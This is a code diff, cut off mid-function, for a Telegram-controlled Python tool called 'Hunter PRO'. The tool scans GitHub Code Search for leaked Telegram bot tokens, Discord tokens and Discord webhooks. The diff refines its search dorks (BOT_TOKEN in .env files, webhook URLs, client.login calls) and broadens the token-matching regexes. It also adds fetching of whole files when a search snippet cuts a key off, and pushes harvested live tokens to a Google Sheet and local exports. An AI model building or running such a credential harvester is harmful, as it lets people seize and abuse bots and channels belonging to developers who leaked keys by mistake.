@@ -55,8 +55,8 @@ LIVE_DB_FILE = os.getenv("LIVE_DB_FILE", "live_tokens.json")
 
 MAX_LOG_LINES = 15
 MAX_SEEN_LINES = 15000
-GITHUB_PACING_SLEEP = 5.5
-TARGET_TIMEOUT = (2.0, 3.5)
+GITHUB_PACING_SLEEP = 7.5
+TARGET_TIMEOUT = (2.5, 4.5)
 
 if not CONTROL_BOT_TOKEN:
     raise RuntimeError("Не задана переменная окружения CONTROL_BOT_TOKEN!")
@@ -66,7 +66,7 @@ app = Flask(__name__)
 
 search_session = requests.Session()
 search_session.headers.update({
-    "User-Agent": "HunterPRO-Scanner/8.9 (+https://github.com)",
+    "User-Agent": "HunterPRO-Scanner/9.2 (+https://github.com)",
     "Accept": "application/json",
 })
 
@@ -136,49 +136,77 @@ _install_thread_excepthook()
 # 3. РЕГУЛЯРНЫЕ ВЫРАЖЕНИЯ, РЕЖИМЫ ОХОТЫ И СЛОВАРИ
 # =====================================================================
 TG_TOKEN_RE = re.compile(
-    r"\b\d{8,10}:AA[A-Za-z0-9_-]{32}\b|\b\d{8,10}:[A-Za-z0-9_-]{35}\b"
+    r"\b\d{8,11}:AA[A-Za-z0-9_-]{32,34}\b|\b\d{8,11}:[A-Za-z0-9_-]{35}\b"
 )
 DISCORD_TOKEN_RE = re.compile(
-    r"[MN][A-Za-z\d]{23}\.[\w-]{6}\.[\w-]{27}"
+    r"\b[MN][A-Za-z\d]{23,27}\.[\w-]{6}\.[\w-]{27,38}\b"
 )
 DISCORD_WEBHOOK_RE = re.compile(
     r"https://(?:ptb\.|canary\.)?discord(?:app)?\.com/api/webhooks/\d+/[A-Za-z0-9_-]+"
 )
 
+# Позитивные запросы (GitHub Code Search обязательно требует хотя бы одно реальное слово/термин + квалификатор)
 ALL_DORKS = [
-    "BOT_TOKEN",
-    "TELEGRAM_BOT_TOKEN",
-    "bot_token",
-    "api.telegram.org/bot",
-    "DISCORD_TOKEN",
-    "discord.com/api/webhooks",
+    '"api.telegram.org/bot" language:Python',
+    '"api.telegram.org/bot" language:JavaScript',
+    '"BOT_TOKEN" filename:.env',
+    '"TELEGRAM_BOT_TOKEN" filename:.env',
+    '"BOT_TOKEN" filename:config.py',
+    '"BOT_TOKEN" filename:settings.py',
+    '"BOT_TOKEN" filename:config.json',
+    '"telebot.TeleBot" language:Python',
+    '"aiogram" "BOT_TOKEN" language:Python',
+    '"python-telegram-bot" "TOKEN" language:Python',
+    '"discord.com/api/webhooks" language:Python',
+    '"discord.com/api/webhooks" language:JavaScript',
+    '"DISCORD_TOKEN" filename:.env',
+    '"DISCORD_BOT_TOKEN" filename:.env',
+    '"discord.Client" "token" language:JavaScript',
 ]
 
 TG_DORKS = [
-    "BOT_TOKEN",
-    "TELEGRAM_BOT_TOKEN",
-    "bot_token",
-    "api.telegram.org/bot",
-    "TELEBOT_TOKEN",
+    '"api.telegram.org/bot" language:Python',
+    '"api.telegram.org/bot" language:JavaScript',
+    '"api.telegram.org/bot" language:PHP',
+    '"BOT_TOKEN" filename:.env',
+    '"TELEGRAM_BOT_TOKEN" filename:.env',
+    '"TG_TOKEN" filename:.env',
+    '"BOT_TOKEN" filename:config.py',
+    '"BOT_TOKEN" filename:settings.py',
+    '"BOT_TOKEN" filename:config.json',
+    '"telebot.TeleBot" language:Python',
+    '"Bot(token=" language:Python',
+    '"ApplicationBuilder().token" language:Python',
 ]
 
 DC_DORKS = [
-    "DISCORD_TOKEN",
-    "discord.com/api/webhooks",
-    "DISCORD_BOT_TOKEN",
-    "webhook_url",
+    '"discord.com/api/webhooks" language:Python',
+    '"discord.com/api/webhooks" language:JavaScript',
+    '"discord.com/api/webhooks" filename:.env',
+    '"discord.com/api/webhooks" filename:config.json',
+    '"DISCORD_TOKEN" filename:.env',
+    '"DISCORD_BOT_TOKEN" filename:.env',
+    '"DISCORD_TOKEN" filename:config.py',
+    '"DISCORD_TOKEN" filename:config.json',
+    '"client.login(" language:JavaScript',
+    '"bot.run(" "discord" language:Python',
 ]
 
 CONFIG_DORKS = [
-    "BOT_TOKEN",
-    "TELEGRAM_BOT_TOKEN",
-    "DISCORD_TOKEN",
-    "discord.com/api/webhooks",
+    '"BOT_TOKEN" filename:.env',
+    '"TELEGRAM_BOT_TOKEN" filename:.env',
+    '"DISCORD_TOKEN" filename:.env',
+    '"WEBHOOK_URL" filename:.env',
+    '"BOT_TOKEN" filename:config.py',
+    '"TELEGRAM_TOKEN" filename:config.py',
+    '"BOT_TOKEN" filename:settings.py',
+    '"BOT_TOKEN" filename:config.json',
+    '"DISCORD_TOKEN" filename:config.json',
+    '"discord.com/api/webhooks" filename:config.json',
 ]
 
 NOISE_FILTERS = (
-    "NOT example NOT sample NOT YOUR_TOKEN NOT token_here NOT placeholder "
-    "NOT malicious NOT test NOT dummy"
+    "NOT YOUR_TOKEN NOT token_here NOT placeholder NOT example_token NOT dummy"
 )
 
 SKIP_REPOS_SUBSTRINGS = (
@@ -187,22 +215,6 @@ SKIP_REPOS_SUBSTRINGS = (
     "advisories",
     "cve-",
 )
-
-TARGET_FILENAMES = [
-    "",
-    "",
-    "filename:.env",
-    "filename:config.py",
-    "filename:settings.py",
-    "filename:config.json",
-]
-
-CONFIG_FILENAMES = [
-    "filename:.env",
-    "filename:config.py",
-    "filename:settings.py",
-    "filename:config.json",
-]
 
 HUNT_MODES = {
     "all": "Всё подряд",
@@ -265,14 +277,15 @@ search_state: Dict[str, Any] = {
     "logs": [],
     "phrase": "Готов к работе",
     "_last_manual_token": None,
+    "_dork_cursor": 0,
 }
 
 awaiting_manual_check: Dict[int, float] = {}
 sent_critical_alerts: Set[str] = set()
 
 _cached_worksheet = None
-_sheets_init_attempted = False
 _sheets_last_error = ""
+_sheets_last_attempt_ts = 0.0
 
 
 def is_admin(chat_id: Optional[int], user_id: Optional[int] = None) -> bool:
@@ -351,7 +364,7 @@ def notify_critical_error(alert_key: str, title: str, details: str) -> None:
         f"🚨 <b>КРИТИЧЕСКОЕ ПРЕДУПРЕЖДЕНИЕ</b>\n\n"
         f"<b>{safe_title}</b>\n"
         f"<code>{safe_details}</code>\n\n"
-        f"<i>Повторное оповещение по этой проблеме подавлено до перезапуска.</i>"
+        f"<i>Повторное оповещение по этой проблеме подавлено до восстановления.</i>"
     )
     try:
         bot.send_message(
@@ -370,94 +383,150 @@ def reset_critical_alert(alert_key: str) -> None:
 
 
 # =====================================================================
-# 5. GOOGLE SHEETS (КЭШИРОВАНИЕ + РЕКОННЕКТ + АЛЕРТЫ)
+# 5. GOOGLE SHEETS (ИСПРАВЛЕННОЕ ПОДКЛЮЧЕНИЕ, АВТО-РЕКОННЕКТ И ДИАГНОСТИКА)
 # =====================================================================
+def _extract_spreadsheet_id(raw_value: str) -> str:
+    val = (raw_value or "").strip()
+    if not val:
+        return ""
+    match = re.search(r"/spreadsheets/d/([a-zA-Z0-9-_]+)", val)
+    if match:
+        return match.group(1)
+    return val
+
+
 def _parse_google_credentials() -> Dict[str, Any]:
-    if GOOGLE_CREDS_B64:
-        raw_b64 = GOOGLE_CREDS_B64.strip()
-        missing_padding = len(raw_b64) % 4
-        if missing_padding:
-            raw_b64 += "=" * (4 - missing_padding)
+    raw_source = GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW
+    if not raw_source:
+        raise ValueError("Не заданы GOOGLE_CREDS_B64 или GOOGLE_CREDS_JSON")
+
+    cleaned = raw_source.strip().strip('"').strip("'")
+
+    # 1. Пробуем сначала как прямой JSON (часто в GOOGLE_CREDS_B64 кладут обычный JSON)
+    if cleaned.startswith("{"):
         try:
-            decoded = base64.b64decode(raw_b64).decode("utf-8")
-            return json.loads(decoded)
-        except Exception as b64_err:
-            try:
-                return json.loads(GOOGLE_CREDS_B64)
-            except Exception:
-                raise ValueError(f"Ошибка декодирования GOOGLE_CREDS_B64: {b64_err}")
+            data = json.loads(cleaned)
+            if isinstance(data, dict):
+                if "private_key" in data and isinstance(data["private_key"], str):
+                    data["private_key"] = data["private_key"].replace("\\n", "\n")
+                return data
+        except Exception:
+            pass
 
-    if GOOGLE_CREDS_JSON_RAW:
-        return json.loads(GOOGLE_CREDS_JSON_RAW)
+    # 2. Декодируем Base64 (удаляя переносы строк и восстанавливая padding)
+    b64_clean = re.sub(r"\s+", "", cleaned)
+    missing_padding = len(b64_clean) % 4
+    if missing_padding:
+        b64_clean += "=" * (4 - missing_padding)
 
-    raise ValueError("Не заданы GOOGLE_CREDS_B64 или GOOGLE_CREDS_JSON")
+    try:
+        decoded_bytes = base64.b64decode(b64_clean)
+        decoded_str = decoded_bytes.decode("utf-8-sig").strip()
+        data = json.loads(decoded_str)
+        if not isinstance(data, dict):
+            raise ValueError("Расшифрованный JSON не является объектом")
+        if "private_key" in data and isinstance(data["private_key"], str):
+            data["private_key"] = data["private_key"].replace("\\n", "\n")
+        return data
+    except Exception as exc:
+        raise ValueError(f"Не удалось прочитать ключи Google Service Account: {exc}")
 
 
 def get_google_worksheet(force_reconnect: bool = False):
-    global _cached_worksheet, _sheets_init_attempted, _sheets_last_error
+    global _cached_worksheet, _sheets_last_error, _sheets_last_attempt_ts
 
-    if not SPREADSHEET_ID:
-        _sheets_last_error = "Не задан SPREADSHEET_ID"
+    clean_sheet_id = _extract_spreadsheet_id(SPREADSHEET_ID)
+    if not clean_sheet_id:
+        _sheets_last_error = "Не задан или пуст SPREADSHEET_ID"
         return None
 
     with sheets_lock:
         if _cached_worksheet is not None and not force_reconnect:
             return _cached_worksheet
 
-        if _sheets_init_attempted and not force_reconnect and _sheets_last_error:
+        # Если недавно была ошибка (меньше 20 секунд назад), не долбим API каждую секунду,
+        # но разрешаем повторную попытку вместо вечной блокировки!
+        now_ts = time.time()
+        if not force_reconnect and _sheets_last_error and (now_ts - _sheets_last_attempt_ts) < 20.0:
             return None
 
-        _sheets_init_attempted = True
+        _sheets_last_attempt_ts = now_ts
         try:
             creds_dict = _parse_google_credentials()
+            client_email = creds_dict.get("client_email", "неизвестный email")
             scopes = [
                 "https://www.googleapis.com/auth/spreadsheets",
                 "https://www.googleapis.com/auth/drive",
             ]
             creds = Credentials.from_service_account_info(creds_dict, scopes=scopes)
             client = gspread.authorize(creds)
-            spreadsheet = client.open_by_key(SPREADSHEET_ID)
+
+            try:
+                spreadsheet = client.open_by_key(clean_sheet_id)
+            except gspread.exceptions.APIError as api_exc:
+                err_txt = str(api_exc)
+                if "403" in err_txt or "PERMISSION_DENIED" in err_txt:
+                    raise RuntimeError(
+                        f"Нет доступа к таблице! Дай доступ 'Редактор' для: {client_email}"
+                    )
+                if "404" in err_txt or "NOT_FOUND" in err_txt:
+                    raise RuntimeError(
+                        f"Таблица с ID '{clean_sheet_id}' не найдена (проверь SPREADSHEET_ID)"
+                    )
+                raise
 
             if SHEET_NAME:
-                worksheet = spreadsheet.worksheet(SHEET_NAME)
+                try:
+                    worksheet = spreadsheet.worksheet(SHEET_NAME)
+                except gspread.exceptions.WorksheetNotFound:
+                    avail = [ws.title for ws in spreadsheet.worksheets()]
+                    add_log(f"⚠️ Лист '{SHEET_NAME}' не найден (доступны: {avail}), беру первый лист")
+                    worksheet = spreadsheet.sheet1
             else:
                 worksheet = spreadsheet.sheet1
 
             first_row = worksheet.row_values(1)
             if not first_row:
-                worksheet.append_row([
-                    "Время",
-                    "Платформа",
-                    "Имя / Цель",
-                    "Токен / URL",
-                    "Источник",
-                    "Скам?",
-                ])
+                worksheet.append_row(
+                    [
+                        "Время",
+                        "Платформа",
+                        "Имя / Цель",
+                        "Токен / URL",
+                        "Источник",
+                        "Скам?",
+                    ],
+                    value_input_option="USER_ENTERED",
+                )
 
             _cached_worksheet = worksheet
             _sheets_last_error = ""
             reset_critical_alert("sheets_error")
-            add_log(f"☁️ Google Sheets подключён: '{spreadsheet.title}' -> '{worksheet.title}'")
+            add_log(f"☁️ Google Таблица подключена: '{spreadsheet.title}' -> '{worksheet.title}'")
             return _cached_worksheet
 
         except Exception as exc:
-            _sheets_last_error = str(exc)
+            _cached_worksheet = None
+            _sheets_last_error = str(exc) or exc.__class__.__name__
             notify_critical_error(
                 "sheets_error",
-                "Отвалился или не настроен Google Sheets",
+                "Ошибка подключения к Google Таблице",
                 _sheets_last_error,
             )
             return None
 
 
-def save_to_google_sheets(data: Dict[str, Any]) -> bool:
-    if not SPREADSHEET_ID or (not GOOGLE_CREDS_B64 and not GOOGLE_CREDS_JSON_RAW):
-        return False
+def save_to_google_sheets(data: Dict[str, Any]) -> Tuple[bool, str]:
+    clean_sheet_id = _extract_spreadsheet_id(SPREADSHEET_ID)
+    if not clean_sheet_id:
+        return False, "Не задан SPREADSHEET_ID"
+    if not GOOGLE_CREDS_B64 and not GOOGLE_CREDS_JSON_RAW:
+        return False, "Не заданы GOOGLE_CREDS_B64 / GOOGLE_CREDS_JSON"
 
     with sheets_lock:
         worksheet = get_google_worksheet(force_reconnect=False)
         if worksheet is None:
-            return False
+            return False, _sheets_last_error or "Не удалось открыть лист таблицы"
 
         timestamp = kyiv_time_str("%Y-%m-%d %H:%M:%S")
         row = [
@@ -473,24 +542,56 @@ def save_to_google_sheets(data: Dict[str, Any]) -> bool:
             worksheet.append_row(row, value_input_option="USER_ENTERED")
             reset_critical_alert("sheets_write_error")
             add_log("☁️ Записано в Google Таблицу!")
-            return True
+            return True, "OK"
         except Exception as exc:
-            add_log(f"⚠️ Переподключаюсь к Google Sheets ({str(exc)[:30]})...")
+            err_msg = str(exc) or exc.__class__.__name__
+            add_log(f"⚠️ Переподключаюсь к Google Таблице ({err_msg[:35]})...")
             worksheet = get_google_worksheet(force_reconnect=True)
             if worksheet is not None:
                 try:
                     worksheet.append_row(row, value_input_option="USER_ENTERED")
                     reset_critical_alert("sheets_write_error")
                     add_log("☁️ Записано в Google Таблицу после реконнекта!")
-                    return True
+                    return True, "OK"
                 except Exception as retry_exc:
+                    retry_msg = str(retry_exc) or retry_exc.__class__.__name__
                     notify_critical_error(
                         "sheets_write_error",
-                        "Ошибка записи строки в Google Sheets",
-                        str(retry_exc),
+                        "Ошибка записи строки в Google Таблицу",
+                        retry_msg,
                     )
-                    return False
-            return False
+                    return False, retry_msg
+            return False, _sheets_last_error or err_msg
+
+
+def test_google_sheets_connection() -> str:
+    global _cached_worksheet
+    with sheets_lock:
+        _cached_worksheet = None
+
+    ws = get_google_worksheet(force_reconnect=True)
+    if ws is None:
+        return f"❌ <b>Ошибка подключения:</b>\n<code>{html.escape(_sheets_last_error or 'Неизвестная ошибка')}</code>"
+
+    try:
+        test_row = [
+            kyiv_time_str("%Y-%m-%d %H:%M:%S"),
+            "TEST",
+            "HunterPRO_Check",
+            "Тестовая запись проверки связи",
+            "manual-test",
+            "Нет",
+        ]
+        ws.append_row(test_row, value_input_option="USER_ENTERED")
+        return (
+            f"✅ <b>Google Таблица работает!</b>\n"
+            f"• Документ: <code>{html.escape(ws.spreadsheet.title)}</code>\n"
+            f"• Лист: <code>{html.escape(ws.title)}</code>\n"
+            f"• Тестовая строка успешно добавлена."
+        )
+    except Exception as exc:
+        err_txt = str(exc) or exc.__class__.__name__
+        return f"⚠️ <b>Лист открыт, но запись не прошла:</b>\n<code>{html.escape(err_txt)}</code>"
 
 
 # =====================================================================
@@ -548,7 +649,7 @@ def load_live_tokens() -> List[Dict[str, Any]]:
             return []
 
 
-def save_live_token(token_data: Dict[str, Any]) -> bool:
+def save_live_token(token_data: Dict[str, Any], sync_sheets: bool = True) -> bool:
     added = False
     with db_lock:
         live_list = []
@@ -572,7 +673,7 @@ def save_live_token(token_data: Dict[str, Any]) -> bool:
             except Exception as exc:
                 add_log(f"❌ Ошибка сохранения {LIVE_DB_FILE}: {str(exc)[:30]}")
 
-    if added:
+    if added and sync_sheets:
         threading.Thread(
             target=save_to_google_sheets,
             args=(token_data,),
@@ -591,7 +692,7 @@ def _direct_get_json(
     timeout: Tuple[float, float] = TARGET_TIMEOUT,
 ) -> Tuple[int, Optional[Dict[str, Any]], Optional[str]]:
     req_headers = {
-        "User-Agent": "HunterPRO-Verifier/8.9",
+        "User-Agent": "HunterPRO-Verifier/9.2",
         "Accept": "application/json",
         "Connection": "close",
     }
@@ -845,7 +946,7 @@ def manual_check_target(raw_input: str) -> Tuple[str, Optional[Dict[str, Any]]]:
 
 
 # =====================================================================
-# 8. ПОИСК ПО GITHUB И GITLAB (ПЕРЕРАБОТАННЫЙ БЛОК ЗАПРОСОВ И ПАУЗ)
+# 8. ПОИСК ПО GITHUB И GITLAB (ИСПРАВЛЕННЫЙ CODE SEARCH + ЧТЕНИЕ ФАЙЛОВ)
 # =====================================================================
 def _sleep_respecting_stop(seconds: float) -> None:
     trace(f"Сон {seconds:.1f}с (с проверкой stop_requested)")
@@ -911,24 +1012,49 @@ def extract_findings_from_text(
 
 
 def _build_search_query(hunt_mode: str) -> str:
-    # Без жёсткой связки language + filename, чтобы не резать выдачу в ноль
     if hunt_mode == "tg":
-        base = random.choice(TG_DORKS)
-        file_filter = random.choice(TARGET_FILENAMES)
+        pool = TG_DORKS
     elif hunt_mode == "dc":
-        base = random.choice(DC_DORKS)
-        file_filter = random.choice(TARGET_FILENAMES)
+        pool = DC_DORKS
     elif hunt_mode == "env":
-        base = random.choice(CONFIG_DORKS)
-        file_filter = random.choice(CONFIG_FILENAMES)
+        pool = CONFIG_DORKS
     else:
-        base = random.choice(ALL_DORKS)
-        file_filter = random.choice(TARGET_FILENAMES)
+        pool = ALL_DORKS
 
-    parts = [base, NOISE_FILTERS, "in:file"]
-    if file_filter:
-        parts.append(file_filter)
-    return " ".join(parts)
+    with state_lock:
+        idx = search_state.get("_dork_cursor", 0)
+        search_state["_dork_cursor"] = idx + 1
+
+    base = pool[idx % len(pool)]
+    return f"{base} {NOISE_FILTERS}"
+
+
+def _fetch_github_raw_file(item: Dict[str, Any], headers: Dict[str, str]) -> str:
+    """Если text_matches пустой или обрезан, подгружаем содержимое найденного файла."""
+    api_url = item.get("url")
+    if not api_url:
+        return ""
+    try:
+        meta_resp = search_session.get(api_url, headers=headers, timeout=(2.0, 4.0))
+        if meta_resp.status_code != 200:
+            return ""
+        meta = meta_resp.json()
+        if not isinstance(meta, dict):
+            return ""
+
+        content_b64 = meta.get("content")
+        if content_b64 and meta.get("encoding") == "base64":
+            raw_bytes = base64.b64decode(content_b64)
+            return raw_bytes[:120000].decode("utf-8", errors="ignore")
+
+        dl_url = meta.get("download_url")
+        if dl_url:
+            raw_resp = search_session.get(dl_url, timeout=(2.0, 4.0))
+            if raw_resp.status_code == 200:
+                return raw_resp.text[:120000]
+    except Exception:
+        return ""
+    return ""
 
 
 def search_github_dynamic() -> Tuple[List[Dict[str, str]], int]:
@@ -961,7 +1087,7 @@ def search_github_dynamic() -> Tuple[List[Dict[str, str]], int]:
     params = {
         "q": query,
         "per_page": 30,
-        "page": random.randint(1, 2),
+        "page": 1,
         "sort": "indexed",
         "order": "desc",
     }
@@ -972,7 +1098,7 @@ def search_github_dynamic() -> Tuple[List[Dict[str, str]], int]:
             "https://api.github.com/search/code",
             headers=headers,
             params=params,
-            timeout=(2.5, 6.0),
+            timeout=(3.0, 7.0),
         )
         dt = time.time() - t0
         rem = resp.headers.get("X-RateLimit-Remaining")
@@ -990,6 +1116,16 @@ def search_github_dynamic() -> Tuple[List[Dict[str, str]], int]:
                 search_state["stop_requested"] = True
             return [], 401
 
+        if resp.status_code == 422:
+            err_msg = ""
+            try:
+                err_msg = resp.json().get("message", "")
+            except Exception:
+                pass
+            add_log(f"⚠️ GitHub отклонил запрос (422): {err_msg[:45]}")
+            _sleep_respecting_stop(4)
+            return [], 422
+
         if resp.status_code in (403, 429):
             wait_sec = 65
             if reset_hdr and reset_hdr.isdigit():
@@ -1004,12 +1140,18 @@ def search_github_dynamic() -> Tuple[List[Dict[str, str]], int]:
         reset_critical_alert("github_401")
         payload = resp.json()
         items = payload.get("items") or [] if isinstance(payload, dict) else []
-        trace(f"GitHub items count: {len(items)}")
+        total_count = payload.get("total_count", len(items)) if isinstance(payload, dict) else len(items)
+        trace(f"GitHub items count: {len(items)} (total_count={total_count})")
 
         skipped_repos = 0
+        raw_reads = 0
         for item in items:
             if not isinstance(item, dict):
                 continue
+            with state_lock:
+                if search_state["stop_requested"]:
+                    break
+
             repo_name = (item.get("repository") or {}).get("full_name") or "unknown/repo"
             if _is_noisy_repo(repo_name):
                 skipped_repos += 1
@@ -1027,16 +1169,28 @@ def search_github_dynamic() -> Tuple[List[Dict[str, str]], int]:
             extracted = extract_findings_from_text(
                 combined, repo_name, html_url, seen_tokens, hunt_mode=hunt_mode
             )
+
+            # Если во фрагменте ключ обрезался или не попал, дочитываем сам файл (до 4 файлов за цикл)
+            if not extracted and raw_reads < 4:
+                raw_reads += 1
+                full_text = _fetch_github_raw_file(item, headers)
+                if full_text:
+                    extracted = extract_findings_from_text(
+                        full_text, repo_name, html_url, seen_tokens, hunt_mode=hunt_mode
+                    )
+
             for item_found in extracted:
                 append_seen_token(item_found["token"])
                 seen_tokens.add(item_found["token"])
                 findings.append(item_found)
 
-        add_log(f"📦 GitHub нашёл кандидатов: {len(findings)} (пропущено шумных репо: {skipped_repos})")
+        add_log(
+            f"📦 GitHub файлов: {len(items)}, новых ключей: {len(findings)} (шумных: {skipped_repos})"
+        )
 
         extra_sleep = 0.0
         if rem is not None and rem.isdigit() and int(rem) <= 2:
-            extra_sleep = 6.0
+            extra_sleep = 8.0
         _sleep_respecting_stop(GITHUB_PACING_SLEEP + extra_sleep)
         trace("search_github_dynamic: конец")
         return findings, 200
@@ -1511,21 +1665,31 @@ def send_welcome(message: types.Message):
     if not is_admin(message.chat.id, user_id):
         return
 
-    sheets_ok = bool(SPREADSHEET_ID and (GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW))
-    sheets_status = "подключён" if sheets_ok else "не настроен"
+    clean_id = _extract_spreadsheet_id(SPREADSHEET_ID)
+    has_creds = bool(GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW)
+    if not clean_id or not has_creds:
+        sheets_status = "не заданы переменные"
+    elif _cached_worksheet is not None:
+        sheets_status = f"подключена ({_cached_worksheet.title})"
+    elif _sheets_last_error:
+        sheets_status = f"ошибка: {_sheets_last_error[:35]}"
+    else:
+        sheets_status = "готова к подключению"
+
     snap = get_state_snapshot()
     cur_filter = FILTER_MODES.get(snap["filter_mode"], snap["filter_mode"])
     cur_hunt = HUNT_MODES.get(snap["hunt_mode"], snap["hunt_mode"])
 
     welcome_text = (
-        "👋 <b>Пульт Hunter PRO v8.9</b>\n"
-        "Сканер токенов и вебхуков с ручной проверкой, досье (вкл. webhook), режимами охоты, фильтрами и экспортом.\n\n"
-        f"☁️ Google Sheets: <code>{html.escape(sheets_status)}</code>\n"
+        "👋 <b>Пульт Hunter PRO v9.2</b>\n"
+        "Сканер токенов и вебхуков с рабочим Google Sheets, досье, режимами охоты и экспортом.\n\n"
+        f"☁️ Google Таблица: <code>{html.escape(sheets_status)}</code>\n"
         f"🎯 Охота: <code>{html.escape(cur_hunt)}</code>\n"
         f"🎛 Фильтр сессии: <code>{html.escape(cur_filter)}</code>\n"
         f"🗂 Записей в базе: <code>{len(load_live_tokens())}</code>\n\n"
         "<b>Команды:</b>\n"
         "/check &lt;токен или webhook&gt; — ручная проверка\n"
+        "/sheets — проверить и записать тест в Google Таблицу\n"
         "/hunt — выбрать режим охоты\n"
         "/filter — переключить фильтр сессии\n"
         "/status — быстрый статус"
@@ -1536,6 +1700,29 @@ def send_welcome(message: types.Message):
         reply_markup=get_main_menu(),
         parse_mode="HTML",
     )
+
+
+@bot.message_handler(commands=["sheets"])
+def cmd_test_sheets(message: types.Message):
+    user_id = message.from_user.id if message.from_user else None
+    if not is_admin(message.chat.id, user_id):
+        return
+
+    wait_msg = bot.send_message(message.chat.id, "⏳ <i>Проверяю связь с Google Таблицей...</i>", parse_mode="HTML")
+
+    def _worker():
+        res_html = test_google_sheets_connection()
+        try:
+            bot.edit_message_text(
+                chat_id=message.chat.id,
+                message_id=wait_msg.message_id,
+                text=res_html,
+                parse_mode="HTML",
+            )
+        except Exception:
+            bot.send_message(message.chat.id, res_html, parse_mode="HTML")
+
+    threading.Thread(target=_worker, name="SheetsTest", daemon=True).start()
 
 
 @bot.message_handler(commands=["status"])
@@ -1550,10 +1737,18 @@ def cmd_status(message: types.Message):
     limit_str = "∞" if snap["limit_live"] >= 999 else str(snap["limit_live"])
     running_str = "Активен" if snap["is_searching"] else "Остановлен"
 
+    if _cached_worksheet is not None:
+        sh_info = f"Подключена ({_cached_worksheet.title})"
+    elif _sheets_last_error:
+        sh_info = f"Ошибка: {_sheets_last_error[:40]}"
+    else:
+        sh_info = "Не инициализирована"
+
     text = (
         f"📡 <b>Статус Hunter PRO</b>\n\n"
         f"• Состояние: <code>{html.escape(running_str)}</code>\n"
         f"• Статус задачи: <code>{html.escape(snap['status_text'])}</code>\n"
+        f"• Google Таблица: <code>{html.escape(sh_info)}</code>\n"
         f"• Охота: <code>{html.escape(cur_hunt)}</code>\n"
         f"• Время: <code>{html.escape(snap['time'])}</code>\n"
         f"• Проверено: <code>{snap['checked_tokens']}</code>\n"
@@ -1748,7 +1943,7 @@ def _run_manual_check_and_reply(chat_id: int, target_str: str) -> None:
         if token_info is not None:
             markup = types.InlineKeyboardMarkup()
             markup.add(
-                types.InlineKeyboardButton("💾 Сохранить в базу и Sheets", callback_data="save_manual_last")
+                types.InlineKeyboardButton("💾 Сохранить в базу и Таблицу", callback_data="save_manual_last")
             )
             with state_lock:
                 search_state["_last_manual_token"] = token_info
@@ -1804,12 +1999,18 @@ def cb_save_manual_last(call: types.CallbackQuery):
         bot.answer_callback_query(call.id, "Данные проверки устарели.")
         return
 
-    added = save_live_token(last_item)
-    if added:
-        add_log(f"💾 Ручная находка сохранена в базу: {last_item.get('bot')}")
-        bot.answer_callback_query(call.id, "Сохранено в базу и отправлено в Sheets!")
+    save_live_token(last_item, sync_sheets=False)
+    sheets_ok, sheets_msg = save_to_google_sheets(last_item)
+    if sheets_ok:
+        add_log(f"💾 Ручная находка сохранена в базу и Таблицу: {last_item.get('bot')}")
+        bot.answer_callback_query(call.id, "✅ Сохранено в базу и в Google Таблицу!", show_alert=True)
     else:
-        bot.answer_callback_query(call.id, "Этот ключ уже есть в базе.")
+        add_log(f"⚠️ В базу сохранено, но в Таблицу не записалось: {sheets_msg}")
+        bot.answer_callback_query(
+            call.id,
+            f"⚠️ В локальную базу сохранено, но Таблица выдала ошибку: {sheets_msg[:120]}",
+            show_alert=True,
+        )
 
 
 # --- НАСТРОЙКИ И ОСТАНОВКА ---
@@ -1831,6 +2032,7 @@ def show_settings(message: types.Message):
         types.InlineKeyboardButton("5", callback_data="limit_5"),
         types.InlineKeyboardButton("10", callback_data="limit_10"),
         types.InlineKeyboardButton("∞", callback_data="limit_999"),
+        types.InlineKeyboardButton("☁️ Тест Google Таблицы", callback_data="test_sheets_btn"),
     )
     bot.send_message(
         message.chat.id,
@@ -1841,6 +2043,24 @@ def show_settings(message: types.Message):
         reply_markup=markup,
         parse_mode="HTML",
     )
+
+
+@bot.callback_query_handler(func=lambda call: call.data == "test_sheets_btn")
+def cb_test_sheets_btn(call: types.CallbackQuery):
+    chat_id = call.message.chat.id if call.message else None
+    user_id = call.from_user.id if call.from_user else None
+    if not is_admin(chat_id, user_id):
+        bot.answer_callback_query(call.id, "Доступ запрещён", show_alert=True)
+        return
+
+    bot.answer_callback_query(call.id, "Проверяю таблицу...")
+
+    def _worker():
+        res_html = test_google_sheets_connection()
+        if chat_id:
+            bot.send_message(chat_id, res_html, parse_mode="HTML")
+
+    threading.Thread(target=_worker, name="SheetsBtnTest", daemon=True).start()
 
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("limit_"))
@@ -1906,6 +2126,7 @@ def show_db_menu(message: types.Message):
         types.InlineKeyboardButton("📄 Экспорт .TXT", callback_data="export_txt"),
         types.InlineKeyboardButton("📊 Экспорт .CSV", callback_data="export_csv"),
         types.InlineKeyboardButton("🧾 Экспорт .JSON", callback_data="export_json"),
+        types.InlineKeyboardButton("☁️ Синхр. в Таблицу", callback_data="sync_all_sheets"),
         types.InlineKeyboardButton("🧹 Сброс seen-кэша", callback_data="clear_seen"),
     )
     bot.send_message(
@@ -1916,6 +2137,66 @@ def show_db_menu(message: types.Message):
         reply_markup=markup,
         parse_mode="HTML",
     )
+
+
+@bot.callback_query_handler(func=lambda call: call.data == "sync_all_sheets")
+def cb_sync_all_sheets(call: types.CallbackQuery):
+    chat_id = call.message.chat.id if call.message else None
+    user_id = call.from_user.id if call.from_user else None
+    if not is_admin(chat_id, user_id):
+        bot.answer_callback_query(call.id, "Доступ запрещён", show_alert=True)
+        return
+
+    live_tokens = load_live_tokens()
+    if not live_tokens:
+        bot.answer_callback_query(call.id, "Локальная база пуста.", show_alert=True)
+        return
+
+    bot.answer_callback_query(call.id, f"Выгружаю {len(live_tokens)} записей...")
+
+    def _worker():
+        ws = get_google_worksheet(force_reconnect=True)
+        if ws is None:
+            if chat_id:
+                bot.send_message(
+                    chat_id,
+                    f"❌ <b>Не удалось подключиться к Таблице:</b>\n<code>{html.escape(_sheets_last_error)}</code>",
+                    parse_mode="HTML",
+                )
+            return
+
+        try:
+            existing_col = ws.col_values(4)
+            existing_set = set(existing_col)
+            rows_to_add = []
+            for item in live_tokens:
+                tok = str(item.get("token", ""))
+                if tok and tok not in existing_set:
+                    rows_to_add.append([
+                        str(item.get("found_at") or kyiv_time_str("%Y-%m-%d %H:%M:%S")),
+                        str(item.get("type", "")),
+                        str(item.get("bot", "")),
+                        tok,
+                        str(item.get("url", "")),
+                        "Да" if item.get("scam") else "Нет",
+                    ])
+            if rows_to_add:
